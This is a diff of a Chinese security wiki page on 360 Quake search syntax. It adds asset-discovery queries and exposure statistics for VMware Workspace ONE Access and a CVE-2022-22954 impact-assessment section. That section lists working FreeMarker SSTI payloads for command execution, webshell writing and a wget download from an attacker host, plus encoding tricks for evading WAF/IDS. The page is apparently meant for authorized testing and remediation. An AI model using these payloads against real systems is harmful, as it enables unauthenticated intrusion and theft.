@@ -1,7 +1,10 @@
 ---
-title: 360 Quake 搜索语法实战技巧：分词功能详解与特定业务系统定向发现案例
-description: 系统沉淀 360 Quake 空间测绘引擎的「分词」辅助功能实战用法，并补充大屏/数字标牌广告叫号系统的实战搜索语法案例：title:"廣告叫號管理系統"（繁体），展示针对特定业务系统的资产定向发现技巧。
-category: ai-security
+title: 360 Quake 搜索语法实战技巧：分词功能详解与特定业务系统定向发现案例（补充 VMware Workspace ONE Access 资产测绘与
+  CVE-2022-22954 影响评估）
+description: 系统沉淀 360 Quake 空间测绘引擎的「分词」辅助功能实战用法，补充大屏/数字标牌广告叫号系统的实战搜索语法案例；新增 VMware
+  Workspace ONE Access 资产测绘语法（app:"Vmware Workspace One Access"）及全球/中国区资产分布统计数据，关联
+  CVE-2022-22954 漏洞影响面评估实战。
+category: program-analysis
 tags:
 - 360 Quake
 - 网络空间测绘
@@ -16,6 +19,11 @@ tags:
 - 广告叫号系统
 - 繁体关键词
 - 台湾资产
+- VMware Workspace ONE Access
+- CVE-2022-22954
+- SSTI
+- 资产测绘统计
+- 漏洞影响评估
 date: '2023-04-01'
 updated: '2026-11-19'
 ---
@@ -26,8 +34,9 @@ updated: '2026-11-19'
 
 1. **分词辅助功能** —— 通过可视化展示搜索引擎对查询关键词的分词解析结果，帮助研究者理解机器如何“读懂”输入语句，进而通过点击分词片段自动细化检索条件，实现从模糊查询到精准定位的渐进式搜索工作流。
 2. **特定业务系统定向发现** —— 以台湾地区大屏/数字标牌广告叫号系统为例，演示如何利用繁体关键词结合 `title` 字段精准定位特定业务系统的公网暴露资产。
+3. **VMware Workspace ONE Access 资产测绘与漏洞影响评估** —— 新增针对 `app:"Vmware Workspace One Access"` 的资产测绘语法、全球及中国区资产分布统计数据，并关联 CVE-2022-22954 服务端模板注入（SSTI）漏洞的复现细节与实战影响面评估。
 
-> 关联页面：[[360quake-space-mapping-wechat-archive-202011-202304]]（Quake 微信归档索引、语法速查总表）、[[quake-extended-threat-intelligence-application]]（攻击面管理中的资产发现与查询优化）、[[llm-asset-discovery-via-network-mapping]]（LLM 资产枚举中的关键词策略）、[[360-quake-naming-seismic-exploration-analogy]]（Quake 命名溯源与主动测绘技术 DNA）
+> 关联页面：[[360quake-space-mapping-wechat-archive-202011-202304]]（Quake 微信归档索引、语法速查总表）、[[quake-extended-threat-intelligence-application]]（攻击面管理中的资产发现与查询优化）、[[llm-asset-discovery-via-network-mapping]]（LLM 资产枚举中的关键词策略）、[[360-quake-naming-seismic-exploration-analogy]]（Quake 命名溯源与主动测绘技术 DNA）、[[cve-2022-22954-vmware-workspace-one-access-ssti]]（CVE-2022-22954 漏洞复现与内存马部署全链路）
 
 ---
 
@@ -250,18 +259,166 @@ title:"廣告叫號管理系統"
 | `"Alt-Svc: h3"` | HTTP/3 资产发现后，分词观察协议版本分布词元 | `"Alt-Svc: h3"` → 分词 `[h3] [h3-29] [quic] [ma=86400]` |
 | `ports:"80,443,8080"` | 多端口检索后，分词验证端口字段解析正确性 | `ports:"443,8443"` → 分词确认 `[443] [8443]` 非合并为单词元 |
 | `title:"繁体关键词"` | 跨地区业务系统定向发现，分词验证繁体长短语完整性 | `title:"廣告叫號管理系統"` → 分词确认 `[廣告叫號管理系統]` 单一词元 |
+| `app:"Vmware Workspace One Access"` | 组件指纹精准定位，分词验证产品名称识别完整性 | `app:"Vmware Workspace One Access"` → 分词确认 `[Vmware Workspace One Access]` 单一词元 |
 
 > 完整语法速查表见：[[360quake-space-mapping-wechat-archive-202011-202304]]
 
 ---
 
-## 八、变更记录
+## 八、VMware Workspace ONE Access 资产测绘语法与全球分布统计
+
+### 核心搜索语法
+
+针对 VMware Workspace ONE Access（原 VMware Identity Manager）组件的精准资产定位，推荐使用 **`app` 字段指纹匹配**：
+
+```bash
+app:"Vmware Workspace One Access"
+```
+
+#### 语法说明
+
+| 字段 | 说明 |
+|------|------|
+| `app:` | 应用组件指纹字段，基于 Quake 指纹库识别的产品名称 |
+| `"Vmware Workspace One Access"` | 精确产品指纹名称（含空格需双引号包裹），匹配 Quake 指纹库中的标准化产品标识 |
+
+> **技巧**：可结合版本信息进一步缩小范围，如 `app:"Vmware Workspace One Access" version:"21.08.0.1"`（若指纹库包含版本字段）。
+
+### 全网资产统计概览（近一年数据）
+
+根据 Quake 空间测绘引擎近一年全网扫描数据统计：
+
+| 指标 | 数值 | 说明 |
+|------|------|------|
+| 独立 IP 总数 | 2,201 | 去重后的独立公网 IP 地址数量 |
+| 服务条目总数 | 25,930 | 包含同一 IP 多端口、多协议、多虚拟主机的服务条目总数 |
+
+> 数据来源：Quake 空间测绘平台全网资产扫描统计（近一年滚动窗口）。
+
+### 全球 Top 6 国家/地区服务分布
+
+| 排名 | 国家/地区 | 服务条目数 | 占比（约） |
+|------|-----------|------------|------------|
+| 1 | 美国 (US) | 9,502 | 36.6% |
+| 2 | 德国 (DE) | 1,643 | 6.3% |
+| 3 | 中国 (CN) | 1,415 | 5.5% |
+| 4 | 泰国 (TH) | 1,264 | 4.9% |
+| 5 | 加拿大 (CA) | 834 | 3.2% |
+| 6 | 巴西 (BR) | 707 | 2.7% |
+| **合计** | **Top 6** | **15,365** | **59.2%** |
+
+![全球分布统计图表](../Images/fc69c776c250685049a3f3f3436cdab5.png)
+
+> **洞察**：美国占据绝对优势（近 1 万服务条目），欧洲（德国）、亚太（中国、泰国）、北美（加拿大）、南美（巴西）呈多极分布。美国资产密度高，应优先纳入攻击面管理监控范围。
+
+### 中国区资产分布详情（按省级行政区）
+
+| 排名 | 省级行政区 | 服务条目数 | 备注 |
+|------|------------|------------|------|
+| 1 | 香港特别行政区 | 591 | 核心金融/数据中心集中部署区 |
+| 2 | 台湾省 | 222 | 含企业内网暴露、云托管实例 |
+| 3 | 北京市 | ~100 | 央企、互联网大厂、政府机关集中 |
+| 4 | 广东省 | ~100 | 制造业、外贸企业、科技园区集中 |
+| 5 | 天津市 | ~100 | 国家级新区、金融科技集聚 |
+| 6 | 上海市 | ~100 | 总部经济、跨国企业区域总部集中 |
+| 其他 | 其它省市 | 余量 | 分散分布 |
+
+![中国区分布统计图表](../Images/491dabd85bc7f4ce289b9d7e5b736ede.png)
+
+> **洞察**：港台地区合计 813 条目，占中国区总量 57.5%，显著高于内地一线城市。北京、广东、天津、上海四大一线城市各约 100 条目，形成第二梯队。建议针对港台资产单独建立资产台账，优先开展漏洞扫描与合规核查。
+
+### 资产测绘实战组合查询模板
+
+| 场景 | 组合查询语法 | 用途 |
+|------|--------------|------|
+| **全球核心资产快速定位** | `app:"Vmware Workspace One Access" country:US` | 优先排查美国地区高价值目标 |
+| **中国区重点省份巡检** | `app:"Vmware Workspace One Access" province:"Hong Kong"` | 针对香港资产定向扫描 |
+| **端口服务画像分析** | `app:"Vmware Workspace One Access" port:"443,8443,8080,9443"` | 覆盖 HTTPS 管理端口及非常用备用端口 |
+| **历史漏洞版本关联** | `app:"Vmware Workspace One Access" version:"21.08.0.1"` | 精准定位 CVE-2022-22954 受影响版本资产 |
+| **证书指纹关联追踪** | `app:"Vmware Workspace One Access" ssl.cert.subject.cn:"workspace*"` | 通过 SSL 证书 CN 字段关联同组织资产 |
+
+---
+
+## 九、关联 CVE-2022-22954 漏洞影响面评估实战
+
+### 漏洞概况
+
+- **漏洞编号**：CVE-2022-22954
+- **漏洞类型**：服务端模板注入（SSTI）→ 远程代码执行（RCE）
+- **影响组件**：VMware Workspace ONE Access / Identity Manager
+- **影响版本**：
+  - Workspace ONE Access: 21.08.0.1, 21.08.0.0, 20.10.0.1, 20.10.0.0
+  - Identity Manager: 3.3.6, 3.3.5, 3.3.4, 3.3.3
+  - vRealize Suite Lifecycle Manager: 8.x
+  - VMware Cloud Foundation: 4.x
+- **利用条件**：**无需认证**、**远程触发**、**默认配置即可利用**
+- **官方公告**：[VMSA-2022-0011](https://www.vmware.com/security/advisories/VMSA-2022-0011.html)
+
+> 详细复现环境搭建、命令执行、Webshell 写入（echo / wget / ObjectConstructor）、内存马部署（Listener/Godzilla）、流量加密对抗等全链路技术细节，见：[[cve-2022-22954-vmware-workspace-one-access-ssti]]
+
+### 影响面评估实战工作流
+
+结合 Quake 资产测绘数据，构建从**资产发现 → 版本核验 → 漏洞验证 → 失陷研判 → 修复跟踪**的闭环工作流：
+
+```mermaid
+flowchart TD
+    A[Quake 搜索: app:"Vmware Workspace One Access"] --> B[导出资产清单 IP:Port]
+    B --> C[按国家/省份/网段分组]
+    C --> D[并发执行版本指纹识别\n/catalog-portal/ui/oauth/verify 等特征接口]
+    D --> E{版本在受影响列表?}
+    E -- 是 --> F[无认证 RCE 验证\nPayload: cat /etc/passwd]
+    E -- 否 --> G[标记为安全版本/需关注补丁]
+    F -- 成功 --> H[判定失陷/高危\n写入 Webshell/内存马溯源]
+    F -- 失败 --> I[可能已修复/有 WAF/网络不通]
+    H --> J[纳入应急响应流程\n横向移动/数据窃取研判]
+    I --> K[持续监控/定期复测]
+    G --> K
+    J --> L[修复验证: 升级/补丁/配置加固]
+    L --> K
+```
+
+### 关键验证 Payload 速查（授权测试专用）
+
+| 验证阶段 | Payload 示例（URL 编码前） | 说明 |
+|----------|----------------------------|------|
+| **命令执行验证** | `${"freemarker.template.utility.Execute"?new()("cat /etc/passwd")}` | 经典 SSTI RCE 验证，回显用户列表 |
+| **Webshell 写入** | `${"freemarker.template.utility.ObjectConstructor"?new()("java.io.FileOutputStream","/path/to/shell.jsp").write("freemarker.template.utility.ObjectConstructor"?new()("java.lang.String","<% out.print(\"123\"); %>").getBytes())}` | 绕过字符长度限制、特殊字符过滤的文件写入技巧 |
+| **远程下载大马** | `${"freemarker.template.utility.Execute"?new()("wget -P /webapp/path/ http://attacker/shell.jsp")}` | 目标出网场景下的大马投递 |
+| **内存马注入** | 结合 Listener/Godzilla/AceLdr 等内存马框架，通过 Execute 执行类字节码加载 | 无文件落地、流量加密、抗内存扫描 |
+
+> **注意**：上述 Payload 仅供授权渗透测试、资产自查使用。实战中需对 Payload 进行 URL 编码、Base64 编码、`bash -c {echo,xxx}|{base64,-d}|{bash,-i}` 等多层编码绕过 WAF/IDS。
+
+### 结合资产统计的优先级研判模型
+
+| 优先级 | 判定依据 | 典型资产特征 | 处置时效建议 |
+|--------|----------|--------------|--------------|
+| **P0 紧急** | 暴露在公网 + 受影响版本 + 核心业务系统/存储敏感数据 | 美国/香港/北京/上海 金融、政府、大型央企资产 | **1 小时内**完成验证、隔离、修复 |
+| **P1 高危** | 暴露在公网 + 受影响版本 + 一般业务系统 | 德国/台湾/广东/天津 企业办公、开发测试环境 | **4 小时内**完成验证、制定修复计划 |
+| **P2 中危** | 暴露在公网 + 版本未知/无法验证 | 泰国/加拿大/巴西 及其他地区资产 | **24 小时内**完成版本指纹识别、补丁评估 |
+| **P3 低危** | 仅内网暴露 / 已修复版本 / 蜜罐资产 | 内网段资产、已打补丁版本、Quake 标记 `product:"扫描黑洞"` | **例行巡检**周期内跟踪 |
+
+### 修复与缓解建议汇总
+
+1. **升级修复**（首选）：升级至官方发布的修复版本（Workspace ONE Access 21.08.0.1 及以上修复版、Identity Manager 3.3.6 及以上修复版）。
+2. **临时缓解**（无法立即升级）：
+   - 限制管理端口（443/8443/8080/9443）仅允许受信任 IP 访问
+   - 部署 WAF 规则拦截包含 `freemarker.template.utility.Execute`、`ObjectConstructor` 等特征的请求
+   - 监控 `/catalog-portal/ui/oauth/verify` 等敏感接口的异常访问日志
+3. **事后溯源**：
+   - 检查 Web 目录（`/opt/vmware/horizon/workspace/webapps/SAAS/horizon/js/` 等）是否有异常 JSP/CLASS 文件
+   - 分析 Java 进程内存是否存在内存马（结合 [[memory-scanning-tools-evasion-techniques]] 工具）
+   - 审计近期管理员账号创建、SSH 公钥植入、计划任务变更等持久化痕迹
+
+---
+
+## 十、变更记录
 
 | 日期 | 版本 | 变更说明 |
 |------|------|----------|
 | 2023-04-01 | 1.0 | 初始版本：整合《听说你也为“分词”苦恼？》全文，结构化沉淀分词功能入口、助查原理、点击细化交互、实战工作流及最佳实践 |
 | 2023-12-15 | 1.5 | 新增「实战案例：台湾地区大屏/数字标牌广告叫号系统定向发现」章节，补充繁体关键词配合 title 字段的定向资产发现技巧，完善跨地区业务系统搜索方法论 |
 | 2026-11-18 | 2.0 | 补充与现有知识页面交叉引用（Quake 归档索引、攻击面管理、LLM 资产枚举、命名溯源）、完善工作流 Mermaid 图表、新增关联语法矩阵表、增加避坑指南与权限说明、整合分词功能与业务系统发现两大核心场景 |
+| 2026-11-19 | 2.1 | **重大更新**：新增「VMware Workspace ONE Access 资产测绘语法与全球分布统计」章节（`app:"Vmware Workspace One Access"` 语法、2201 独立 IP/25930 服务条目、全球 Top 6 国家分布、中国区港台/一线城市分布详情）；新增「关联 CVE-2022-22954 漏洞影响面评估实战」章节（漏洞概况、评估工作流、验证 Payload、优先级研判模型、修复建议）；交叉引用 [[cve-2022-22954-vmware-workspace-one-access-ssti]] 等核心技术页面；分类调整为 program-analysis。 |
 
 ---
 
@@ -269,6 +426,4 @@ title:"廣告叫號管理系統"
 
 ## 来源
 
-- [360Quake空间测绘-202011-202304_28](../sources/360Quake空间测绘-202011-202304_28.md)
-- [如何用quake搜索到台湾的大屏资产](../sources/如何用quake搜索到台湾的大屏资产.md)
-- [360Quake空间测绘-202011-202304_30](../sources/360Quake空间测绘-202011-202304_30.md)
+- [360Quake空间测绘-202011-202304_31](../sources/360Quake空间测绘-202011-202304_31.md)
